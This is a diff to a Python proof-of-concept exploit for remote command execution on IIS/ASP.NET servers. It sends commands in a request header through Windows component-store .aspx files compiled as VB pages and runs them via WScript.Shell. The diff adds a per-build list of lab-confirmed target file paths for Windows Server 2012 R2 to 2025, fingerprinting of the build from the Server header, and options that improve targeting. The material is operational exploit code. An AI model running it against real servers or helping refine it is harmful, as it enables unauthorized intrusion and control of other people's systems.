@@ -23,6 +23,10 @@ The command travels in a request header and its output comes back as the respons
 is one GET; the page is compiled on the first one and reused afterwards. At the interactive prompt,
 .help lists the controls that are handled locally.
 
+Stock targets are kept per Windows build (--list-targets). --build puts that build's targets first;
+without it the IIS Server header narrows the choice (8.5 = Server 2012 R2). Each wrong candidate costs one
+request (404). Builds 19041 (Windows 10) and Windows 11 have no usable store page: use --target.
+
 Limits: the target file's first pragma site must be inside a Sub (true for the stock targets and for
 pages without server controls or script blocks); the application must use legacy path handling (no
 httpRuntime targetFramework >= 4.6.2); the target must be on the application's volume; commands must be
@@ -74,24 +78,115 @@ EXIT_OK, EXIT_FAILED, EXIT_ERROR = 0, 1, 2
 class StockTarget:
     """A file shipped with Windows that ASP.NET compiles as a dependency-free VB page."""
 
-    path: str     # relative to the drive root, forward slashes
-    seen_on: str  # where it was lab-confirmed
+    path: str        # relative to the drive root, forward slashes
+    build: int       # Windows build the component directory belongs to
+    origin: str      # component it belongs to
+    evidence: str    # what supports it: "exec" (code ran through it), "seen N/M" (present and usable on N of M
+                     # scanned hosts of that build, tools/sxs_verify.py), "computed" (name only, never seen)
 
 
-# Component-store directory names are derived from the component identity, so they are the same on every
-# host at that component version. Other builds need their own entries: tools/find_vb_targets.ps1 lists
-# candidates on a host (rows with Stored=compressed, Runnable=True); pass them with --target or keep them
-# in a --targets-file.
+SXS = "Windows/WinSxS/"
+WEBADMIN = ".NET Web Site Administration Tool (store copy)"
+RDWEB = "RD Web Access component, role not installed"
+PSWA = "PowerShell Web Access resources (en-us media)"
+ESSENTIALS = "Essentials client deployment site (store copy)"
+
+
+def _t(build: int, rel: str, origin: str, evidence: str) -> StockTarget:
+    return StockTarget(SXS + rel, build, origin, evidence)
+
+
+# A component-store directory name holds the component version and a hash of the component identity, so it
+# is the same on every host at that component version and different on every other build. Within one build,
+# OS-base components (tsportalwebpart, clientdeployment, PSWA resources) are stable; netfx4-* directories
+# follow whichever .NET update a host got, so they are listed after them. Formats seen: DCS\x01 (2016, 2022)
+# and DCN\x01 (2012 R2); both read as a directive-less VB page. 12-byte DCH\x01 stubs left by servicing
+# are not listed. Builds 19041 (Windows 10) and 26100 client (Windows 11) hold no usable store page.
+# Per-build order is by evidence. For any other host: tools/sxs_enum.py + sxs_verify.py + build_targets_db.py
+# and --targets-db, or --target / --targets-file.
 STOCK_TARGETS: Tuple[StockTarget, ...] = (
-    StockTarget(
-        "Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/error.aspx",
-        "Windows Server 2022 (build 20348), .NET Framework 4.8 in-box component",
-    ),
-    StockTarget(
-        "Windows/WinSxS/amd64_tsportalwebpart_31bf3856ad364e35_10.0.20348.1_none_be04efa9b8a1c1d2/Default.aspx",
-        "Windows Server 2022 (build 20348), RD Web Access component, role not installed",
-    ),
+    # Windows Server 2022 (20348): 6 hosts scanned
+    _t(20348, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/error.aspx", WEBADMIN, "exec; seen 6/6"),
+    _t(20348, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15806.0_none_a7c19c2403ed1c0f/default.aspx", WEBADMIN, "seen 6/6"),
+    _t(20348, "amd64_tsportalwebfeed_31bf3856ad364e35_10.0.20348.5866_none_df1da25020777741/WebFeed.aspx", RDWEB + " (plain comment-only page)", "seen 6/6"),
+    _t(20348, "amd64_tsportalwebfeed_31bf3856ad364e35_10.0.20348.2849_none_df1b57b220799a01/WebFeed.aspx", RDWEB + " (plain comment-only page)", "seen 6/6"),
+    _t(20348, "amd64_tsportalwebpart_31bf3856ad364e35_10.0.20348.1_none_be04efa9b8a1c1d2/Default.aspx", RDWEB, "exec (lab .405); seen 0/6, removed by servicing"),
+    # Windows Server 2016 (14393): 4 hosts scanned
+    _t(14393, "amd64_tsportalwebpart_31bf3856ad364e35_10.0.14393.4169_none_aa5808974a2aac6c/Default.aspx", RDWEB, "exec (XTK-FS16, 2026-12-09); seen 4/4"),
+    _t(14393, "amd64_clientdeployment-connectsite_31bf3856ad364e35_10.0.14393.0_none_d2443e4100c72a7c/Default.aspx", ESSENTIALS, "exec (XTK-FS16, 2026-12-09); seen 4/4"),
+    _t(14393, "amd64_tsportalwebfeed_31bf3856ad364e35_10.0.14393.4046_none_aca4a72b48a4220f/WebFeed.aspx", RDWEB + " (plain comment-only page)", "exec (XTK-FS16, 2026-12-09); seen 4/4"),
+    _t(14393, "amd64_tsportalwebfeed_31bf3856ad364e35_10.0.14393.0_none_644de88504cde0e5/WebFeed.aspx", RDWEB + " (plain comment-only page)", "seen 4/4"),
+    _t(14393, "msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_10.0.14393.0_en-us_67a5643b8f3f85d7/logon.aspx", PSWA, "exec (XTK-FS16, 2026-12-09); seen 4/4"),
+    _t(14393, "amd64_tsportalwebpart_31bf3856ad364e35_10.0.14393.0_none_620a5da1064dcfc0/Default.aspx", RDWEB, "seen 3/4 (name computed earlier, now observed)"),
+    _t(14393, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15552.17062_none_145a37d52c8d6cc5/error.aspx", WEBADMIN + ", .NET 4.8", "seen 2/4"),
+    _t(14393, "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_10.0.14393.0_none_4f2e7db4d0385808/error.aspx", WEBADMIN + ", .NET 2.0/3.5", "seen 2/4"),
+    _t(14393, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.14305.0_none_b50de10ff887351c/error.aspx", WEBADMIN + ", in-box 4.6.2", "seen 1/4 (stub on 3)"),
+    # Windows Server 2012 R2 (9600): 5 hosts scanned
+    _t(9600, "amd64_tsportalwebpart_31bf3856ad364e35_6.3.9600.16384_none_25545230c39231cd/Default.aspx", RDWEB, "seen 5/5"),
+    _t(9600, "amd64_tsportalwebpart_31bf3856ad364e35_6.3.9600.19599_none_254e432ac39613a2/Default.aspx", RDWEB, "seen 5/5"),
+    _t(9600, "amd64_clientdeployment-connectsite_31bf3856ad364e35_6.3.9600.16384_none_958e32d0be0b8c89/Default.aspx", ESSENTIALS, "seen 5/5"),
+    _t(9600, "amd64_ram-site-accountpage_31bf3856ad364e35_6.3.9600.16384_none_be2fc30a9a4fef1e/Logon.aspx", "Essentials Remote Web Access (store copy)", "seen 5/5"),
+    _t(9600, "msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_6.3.9600.17031_en-us_2b224b0f4c5e3256/logon.aspx", PSWA, "seen 5/5"),
+    _t(9600, "msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_6.3.9600.16384_en-us_2aef58cb4c83e7e4/logon.aspx", PSWA, "seen 5/5"),
+    _t(9600, "amd64_netfx-aspnet_webadmin_b03f5f7f11d50a3a_6.3.9600.16384_none_b33ab571f4144d23/error.aspx", WEBADMIN + ", .NET 2.0/3.5", "seen 3/5"),
+    _t(9600, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9680.16462_none_d9ea727b938d4397/error.aspx", WEBADMIN + ", .NET 4.x", "seen 3/5 (stub on 1)"),
+    _t(9600, "amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.9696.16561_none_daf8cb919299ee7a/error.aspx", WEBADMIN + ", .NET 4.x", "seen 1/5"),
+    # Not observed on any host: names computed for the build's base component version
+    _t(17763, "amd64_tsportalwebpart_31bf3856ad364e35_10.0.17763.1_none_255bdc0b47c49755/Default.aspx", RDWEB, "computed"),
+    _t(26100, "amd64_tsportalwebpart_31bf3856ad364e35_10.0.26100.1_none_31899a865827c5de/Default.aspx", RDWEB + " (Server 2025 only)", "computed"),
 )
+
+BUILD_ALIASES = {"2012r2": 9600, "2016": 14393, "2019": 17763, "2022": 20348, "2025": 26100,
+                 "win10": 19041, "win11": 26100}
+NO_STOCK_TARGET_BUILDS = {19041: "Windows 10", 22000: "Windows 11", 22621: "Windows 11"}
+# Order to try builds in when the host's build is unknown (IIS/10.0 covers 2016 to 2025).
+DEFAULT_BUILD_ORDER = (20348, 14393, 17763, 26100, 9600)
+# Server header -> builds that ship that IIS version.
+IIS_VERSION_BUILDS = {"8.5": (9600,), "8.0": (9200,), "10.0": (20348, 14393, 17763, 26100)}
+
+
+def parse_build(text: str) -> int:
+    key = text.strip().lower().replace(" ", "").replace("server", "")
+    if key in BUILD_ALIASES:
+        return BUILD_ALIASES[key]
+    try:
+        return int(key)
+    except ValueError:
+        raise PocError(f"unknown build {text!r}: give a number (9600, 14393, 17763, 20348, 26100) or "
+                       f"one of {', '.join(BUILD_ALIASES)}") from None
+
+
+def stock_candidates(builds: Sequence[int], only: bool) -> List[str]:
+    """Stock targets of the given builds first (in that order), then, unless only, every other build."""
+    ordered: List[StockTarget] = []
+    for build in builds:
+        ordered += [t for t in STOCK_TARGETS if t.build == build]
+    if not only:
+        rest = [t for t in STOCK_TARGETS if t.build not in builds]
+        rest.sort(key=lambda t: DEFAULT_BUILD_ORDER.index(t.build) if t.build in DEFAULT_BUILD_ORDER else 99)
+        ordered += rest
+    return [t.path for t in ordered]
+
+
+def load_targets_db(path: str, builds: Sequence[int], include_stubs: bool, min_share: float) -> List[str]:
+    """Targets from tools/build_targets_db.py output: chosen builds first, best coverage first."""
+    try:
+        with open(path, "r", encoding="utf-8") as handle:
+            data = json.load(handle)["builds"]
+    except (OSError, ValueError, KeyError) as exc:
+        raise PocError(f"cannot read targets database: {exc}") from exc
+    order = list(builds) + [int(b) for b in data if int(b) not in builds]
+    out: List[str] = []
+    for build in order:
+        for entry in data.get(str(build), []):
+            if entry["kind"] == "stub" and not include_stubs:
+                continue
+            if not entry["path"].lower().endswith((".aspx",)):
+                continue                      # .asmx/.ashx store copies are untested as targets
+            share = entry["hosts_present"] / max(entry["hosts_scanned"], 1)
+            if share >= min_share or entry["kind"] == "stub":
+                out.append(normalize_target(entry["path"]))
+    return out
 
 
 class PocError(Exception):
@@ -234,6 +329,10 @@ class HttpResult:
     status: int
     body: bytes
     seconds: float
+    headers: Tuple[Tuple[str, str], ...] = ()
+
+    def header(self, name: str) -> str:
+        return next((v for k, v in self.headers if k.lower() == name.lower()), "")
 
     @property
     def text(self) -> str:
@@ -297,7 +396,7 @@ class Transport:
                 body = response.read()
             except http.client.IncompleteRead as exc:
                 body = exc.partial
-            return HttpResult(response.status, body, time.monotonic() - started)
+            return HttpResult(response.status, body, time.monotonic() - started, tuple(response.getheaders()))
         except (OSError, http.client.HTTPException) as exc:
             raise TransportError(f"{type(exc).__name__}: {exc}") from exc
         finally:
@@ -312,7 +411,7 @@ STATUS_HINTS = {
     400: "request rejected before compilation (cookieless stage not effective here, or a front end blocked it)",
     401: "the application path requires authentication",
     403: "the application path refused the request",
-    404: "target file not on this host, ASP.NET not enabled, application targets 4.6.2 or later, or host patched",
+    404: "target file not on this host (wrong build or servicing level?), ASP.NET not enabled, application targets 4.6.2 or later, or host patched",
     500: "target reached but the injected page did not compile or run (file not usable as a VB page with this "
          "alias, or WScript.Shell unavailable)",
 }
@@ -376,6 +475,21 @@ class Session:
                 self.target = candidate
                 return output
         return None
+
+
+def fingerprint_builds(transport: Transport, endpoint: Endpoint) -> Tuple[int, ...]:
+    """Builds suggested by the Server header of a plain GET of the application URL (one benign request)."""
+    try:
+        result = transport.get(endpoint.base_path)
+    except TransportError as exc:
+        LOG.debug("fingerprint request failed: %s", exc)
+        return ()
+    server = result.header("Server")
+    LOG.debug("Server header: %r", server, extra={"fields": {"action": "fingerprint", "status": result.status,
+                                                             "server": server}})
+    if server.startswith("Microsoft-IIS/"):
+        return IIS_VERSION_BUILDS.get(server.split("/", 1)[1].strip(), ())
+    return ()
 
 
 def cmd_wrap(command: str) -> str:
@@ -632,6 +746,18 @@ def parse_args(argv: Optional[Sequence[str]]) -> argparse.Namespace:
                              "repeatable, tried in order; default: built-in stock targets")
     parser.add_argument("--targets-file", metavar="FILE",
                         help="text file with one target path per line ('#' starts a comment); tried after any --target")
+    parser.add_argument("-b", "--build", metavar="BUILD",
+                        help="Windows build of the target (9600, 14393, 17763, 20348, 26100 or 2012r2, 2016, 2019, "
+                             "2022, 2025): its stock targets are tried first. Default: guessed from the IIS Server "
+                             "header (8.5 = 2012 R2; 10.0 = 2016 to 2025)")
+    parser.add_argument("--only-build", action="store_true",
+                        help="with --build: do not fall back to stock targets of other builds")
+    parser.add_argument("--targets-db", metavar="FILE",
+                        help="targets database from tools/build_targets_db.py; replaces the built-in stock list")
+    parser.add_argument("--db-min-share", type=float, default=0.0, metavar="F",
+                        help="with --targets-db: skip entries seen on fewer than this share of scanned hosts (0-1)")
+    parser.add_argument("--include-stubs", action="store_true",
+                        help="with --targets-db: also try 12-byte DCH store stubs (untested as targets)")
     parser.add_argument("--up", type=int, default=None, metavar="N",
                         help="number of '...' segments: at least the depth of the application directory plus one, "
                              f"more is harmless (default: as many as the {MAX_URL_SEGMENTS}-segment URL limit of IIS "
@@ -650,6 +776,8 @@ def parse_args(argv: Optional[Sequence[str]]) -> argparse.Namespace:
         parser.error("url is required")
     if args.up is not None and args.up < 1:
         parser.error("--up must be at least 1")
+    if args.only_build and not args.build:
+        parser.error("--only-build needs --build")
     if args.timeout <= 0:
         parser.error("--timeout must be positive")
     return args
@@ -658,7 +786,7 @@ def parse_args(argv: Optional[Sequence[str]]) -> argparse.Namespace:
 def run(args: argparse.Namespace, color: bool) -> int:
     if args.list_targets:
         for stock in STOCK_TARGETS:
-            sys.stdout.write(f"{stock.path}\n    {stock.seen_on}\n")
+            sys.stdout.write(f"[{stock.build}] {stock.path}\n    {stock.origin}; {stock.evidence}\n")
         return EXIT_OK
     endpoint = Endpoint.parse(args.url)
     transport = Transport(endpoint, args.timeout, not args.insecure, args.proxy, args.user_agent)
@@ -667,7 +795,22 @@ def run(args: argparse.Namespace, color: bool) -> int:
     if args.targets_file:
         candidates += load_targets_file(args.targets_file)
     if not candidates:
-        candidates = [stock.path for stock in STOCK_TARGETS]
+        if args.build:
+            builds: Tuple[int, ...] = (parse_build(args.build),)
+        else:
+            builds = fingerprint_builds(transport, endpoint)
+            LOG.info("Build guess from Server header: %s", ", ".join(map(str, builds)) if builds else "none")
+        if builds and all(b in NO_STOCK_TARGET_BUILDS for b in builds):
+            LOG.warning("%s holds no usable store page; pass an application page with --target",
+                        NO_STOCK_TARGET_BUILDS[builds[0]])
+        if args.targets_db:
+            candidates = load_targets_db(args.targets_db, builds, args.include_stubs, args.db_min_share)
+        else:
+            candidates = stock_candidates(builds or DEFAULT_BUILD_ORDER, args.only_build)
+    candidates = list(dict.fromkeys(candidates))          # keep order, drop repeats
+    if not candidates:
+        raise PocError("no target to try")
+    LOG.debug("%d candidate target(s)", len(candidates))
 
     if args.check:
         LOG.info("Checking %s ...", endpoint.origin + endpoint.base_path)
